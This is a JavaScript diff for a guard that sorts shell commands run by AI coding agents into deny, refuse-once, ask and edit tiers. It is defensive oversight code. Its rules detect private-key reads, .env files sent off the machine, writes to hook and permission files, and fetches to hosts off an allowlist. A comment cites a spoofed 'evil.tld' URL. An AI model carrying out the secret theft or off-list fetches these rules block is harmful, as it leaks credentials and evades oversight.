+  const words = cmds.filter((c) => usesFetch([c])).flatMap((c) => c.words);
+  for (const m of words.join(" ").matchAll(/\bhttps?:\/\/([^\s"'`\\|;&<>()]+)/gi)) {
+    // Authority ends at the first /, ? or #.
+    let authority = m[1].split(/[/?#]/)[0];
+    // Strip userinfo — `https://github.com@evil.tld/` is a request to evil.tld.
+    const at = authority.lastIndexOf("@");
+    if (at >= 0) authority = authority.slice(at + 1);
+    // Strip port.
+    authority = authority.split(":")[0];
+    if (authority) hosts.push(authority.toLowerCase());
+  }
+  return hosts;
+}
+
+/** Suffix match on host labels — `github.com` covers `api.github.com`, not `github.com.evil.tld`. */
+function hostMatchesBase(host, base) {
+  const b = String(base).toLowerCase();
+  return host === b || host.endsWith("." + b);
+}
+
+/**
+ * True when EVERY URL the parsed commands fetch targets an allowlisted host.
+ *
+ * Only each URL's host is consulted, never the rest of the command (query params,
+ * headers). No parseable URL, or any host off the list → false. `dirs` locate the
+ * allowlist (`hookContext`).
+ */
+function curlWgetHostAllowed(cmds, dirs) {
+  const hosts = extractUrlHosts(cmds);
+  if (hosts.length === 0) return false;
+  const bases = loadNetworkAllowlistBases(dirs);
+  return hosts.every((h) => [...bases].some((b) => hostMatchesBase(h, b)));
+}
+
+/**
+ * Whether a shell write target is a ledger: a top-level `docs/*.jsonl` or `.bkit/*.jsonl` file
+ * (relative to `root` when absolute). The edit-tool hooks carry the same pattern in
+ * `gateguard-engine.js`.
+ */
+function isLedgerTarget(target, root) {
+  let rel = String(target || "").replace(/\\/g, "/");
+  if (path.isAbsolute(rel) && root) rel = path.relative(root, rel).replace(/\\/g, "/");
+  return /^(?:docs|\.bkit)\/[^/]+\.jsonl$/.test(path.posix.normalize(rel));
+}
+
+// The live hook and permission files; `EDIT_LIVE_PATTERNS` in `gateguard-engine.js` carries the same patterns.
+const LIVE_FILE_PATTERNS = [
+  /^\.claude\/(?:settings(?:\.local)?\.json|hooks\/.+)$/,
+  /^\.cursor\/(?:hooks\.json|hooks\/.+)$/,
+  /^\.codex\/(?:hooks\.json|config\.toml|hooks\/.+|rules\/.+)$/,
+  /^\.opencode\/(?:opencode\.jsonc?|plugins?\/.+)$/,
+  /^\.agents\/plugins\/[^/]+\/(?:hooks\.json|hooks\/.+)$/,
+];
+
+/** Whether a shell write target is a live hook or permission file (relative to `root` when absolute). */
+function isLiveFileTarget(target, root) {
+  let rel = String(target || "").replace(/\\/g, "/");
+  if (path.isAbsolute(rel) && root) rel = path.relative(root, rel).replace(/\\/g, "/");
+  rel = path.posix.normalize(rel);
+  return LIVE_FILE_PATTERNS.some((re) => re.test(rel));
+}
+
+/** Hosts that can show a prompt to the person in the chat. */
+const PROMPTING_HOSTS = ["claude", "cursor"];
+
+/** A hard-deny verdict: refused on every call, on every host. */
+function hardVerdict(parts) {
+  return { tier: "deny", table: "hard", ...parts };
+}
+
 /**
  * The tier a trimmed command falls in, first match wins:
- *   `{ tier: "deny", what, fix }` — blocked on every host;
- *   `{ tier: "ask", what }`       — a destructive / privileged command;
- *   `{ tier: "secret", path }`    — a shell read of an env / secrets / private-key file;
- *   `{ tier: "fetch", edits? }`   — curl / wget to a host off the network allowlist, with the
- *                                   edit evidence of the same command when it has any;
+ *   `{ tier: "deny", table: "hard", id, what, fix }` — blocked on every host, every call;
+ *   `{ tier: "refuse-once", id, what, kind? }` — refused on the first call, run on the identical
+ *                                   retry; `kind` is `secret` (adds `path`) or `fetch` (adds
+ *                                   the same command's edit evidence `edits`);
+ *   `{ tier: "ask", id, what }`   — the production tier in a direct chat on a host that can
+ *                                   prompt (`PROMPTING_HOSTS`); a hard deny everywhere else;
  *   `{ tier: "edit", edits }`     — the shell used as an edit channel (advisory only);
- *   null                          — nothing to say.
- * An allowed fetch never hides an edit in the same command. `edits` is the evidence from
- * `shellEditTargets`. `host` is the hook's host (`codex` cannot prompt); `ctx` is the call's
- * `{ cwd, root, dirs }` (`hookContext`).
+ *   null                          — nothing to say (the allow tier).
+ * A lost-work row is hard unless `ctx.workAtRisk(paths, flags)` is false (`branchAtRisk` for
+ * `git branch -D`); an absent check counts as at risk. With nothing at risk a lost-work or
+ * cleanup row runs in a feature worktree and is refused once in the main checkout
+ * (`ctx.guard.location`). `edits` is the evidence from `shellEditTargets`. `host` is the
+ * hook's host; `ctx` is the call's `{ cwd, root, dirs, guard?, workAtRisk?, branchAtRisk? }`
+ * (`hookContext` through `withGuardContext`).
  */
 function classifyShell(c, host, ctx) {
   if (!c) return null;
   const st = newEvidence(ctx);
   const cmds = shellCommands(c, st);
   const denied = denyRule(cmds);
-  if (denied) return { tier: "deny", ...denied };
-  if (host === "codex" && testsJump(cmds)) {
-    return {
-      tier: "deny",
-      what: "bkit tests jump",
-      fix: "Every bkit tests jump needs the human's approval and Codex cannot ask. Ask the human to run it in their own terminal.",
-    };
-  }
-  // Codex and OpenCode cannot prompt, so a command that exposes a private key's content
-  // (prints it or sends it off the machine) is denied there whatever tier would win; a
-  // command that uses, writes or only names a key file keeps the advisory or hold.
-  const keyRead = host === "codex" || host === "opencode" ? privateKeyContentRead(cmds) : null;
+  if (denied) return { tier: "deny", table: "hard", ...denied };
+  const keyRead = privateKeyContentRead(cmds);
   if (keyRead) {
-    return {
-      tier: "deny",
+    return hardVerdict({
+      id: "key-read",
       what: `a command that exposes the content of ${keyRead}, a private-key file`,
       fix: "NEVER read or send private keys through the shell. Ask the user to run the step that needs the key.",
-    };
+    });
   }
-  const what = askRule(cmds);
-  if (what) return { tier: "ask", what };
-  const secret = shellSecretRead(cmds);
-  if (secret) return { tier: "secret", path: secret };
-  // A limit hit means the rest of the command went unread: hold it rather than pass it.
-  if (st.limit) {
-    return {
-      tier: "ask",
+  const envSent = envSentOffMachine(cmds);
+  if (envSent) {
+    return hardVerdict({
+      id: "env-upload",
+      what: `a command that sends ${envSent}, an env file, off the machine`,
+      fix: "NEVER send a .env file or its values off the machine.",
+    });
+  }
+  const guard = (ctx && ctx.guard) || { mode: "chat", location: "feature" };
+  const hits = tierHits(cmds, guard.location, ctx);
+  const rows = hits.map((h) => h.rule);
+  const tiers = hits.map((h) => hitTier(h, guard.location, ctx));
+  const ownerApply = rows.find((r) => r.kind === "decisions-owner");
+  if (ownerApply && guard.mode === "managed") {
+    return hardVerdict({
+      id: ownerApply.id,
+      what: ownerApply.what,
+      fix: "NEVER apply a decision as the owner from a bkit-manage run. Ask the owner to run it.",
+    });
+  }
+  const lostAt = tiers.indexOf("hard");
+  if (lostAt >= 0) {
+    return hardVerdict({
+      id: rows[lostAt].id,
+      what: rows[lostAt].what,
+      fix: "NEVER run this while uncommitted or unpushed work could be lost. Commit or push it first.",
+    });
+  }
+  if (st.limit === "depth" || st.limit === "command-size") {
+    return hardVerdict({
+      id: "analysis-limit",
       what: `a command whose analysis hit a limit (${st.limit}), so it could hide a guarded command`,
+      fix: "Split it into shorter commands, each within three levels of nesting and 256 KiB.",
+    });
+  }
+  // The parse limit, read before the edit analysis can add its own.
+  const limit = st.limit;
+  // A ledger or live-file write is hard even when a production or refused-once command runs beside it.
+  const edits = typeof shellEditTargets === "function" ? shellEditTargets(cmds, st) : null;
+  const found = edits !== null && hasEditEvidence(edits);
+  const fdTargets = cmds.flatMap((c) => (c.fdRedirects || []).filter((t) => !t.startsWith("&")));
+  const written = (found ? edits.targets : []).concat(fdTargets);
+  const ledger = written.find((t) => isLedgerTarget(t, ctx && (ctx.root || ctx.cwd)));
+  if (ledger) {
+    return hardVerdict({
+      id: "ledger-write",
+      what: `a shell write to ${ledger}, a ledger file`,
+      fix: "NEVER write a ledger file through the shell. Add rows with `bkit ledgers append`.",
+    });
+  }
+  const live = written.find((t) => isLiveFileTarget(t, ctx && (ctx.root || ctx.cwd)));
+  if (live) {
+    return hardVerdict({
+      id: "live-file-write",
+      what: `a shell write to ${live}, a live hook or permission file`,
+      fix: "NEVER write a live hook or permission file through the shell. Ask the user to change it.",
+    });
+  }
+  const production = rows.find((r) => r.tier === "production");
+  if (production) {
+    const id = production.id;
+    const what = production.what || `${production.program} ${production.subcommands[0]}`;
+    if (guard.mode === "chat" && PROMPTING_HOSTS.includes(host)) return { tier: "ask", id, what };
+    return hardVerdict({
+      id,
+      what,
+      fix: "NEVER run a production command from a workflow, a bkit-manage run or a host that cannot prompt. Run it from a direct Claude Code or Cursor chat.",
+    });
+  }
+  const once = rows[tiers.indexOf("refuse-once")];
+  if (once) {
+    return {
+      tier: "refuse-once",
+      id: once.id,
+      what: once.what || `${once.program} ${once.subcommands[0]}`,
     };
   }
-  if (typeof usesFetch !== "function" || typeof shellEditTargets !== "function") return null;
+  const secret = shellSecretRead(cmds);
+  if (secret) {
+    return {
+      tier: "refuse-once",
+      id: "secret-read",
+      kind: "secret",
+      what: `a shell read of ${secret.path}`,
+      path: secret.path,
+    };
+  }
+  if (limit) {
+    return {
+      tier: "refuse-once",
+      id: limit === "deadline" ? "analysis-deadline" : "analysis-limit-once",
+      what: `a command whose analysis hit a limit (${limit}), so it could hide a guarded command`,
+    };
+  }
   const offList = usesFetch(cmds) && !curlWgetHostAllowed(cmds, ctx.dirs);
-  const edits = shellEditTargets(cmds, st);
-  const found = hasEditEvidence(edits);
-  if (offList) return found ? { tier: "fetch", edits } : { tier: "fetch" };
+  if (offList) {
+    const fetched = {
+      tier: "refuse-once",
+      id: "fetch",
+      kind: "fetch",
+      what: "an outbound fetch to a host off the network allowlist",
+    };
+    return found ? { ...fetched, edits } : fetched;
+  }
   return found ? { tier: "edit", edits } : null;
 }
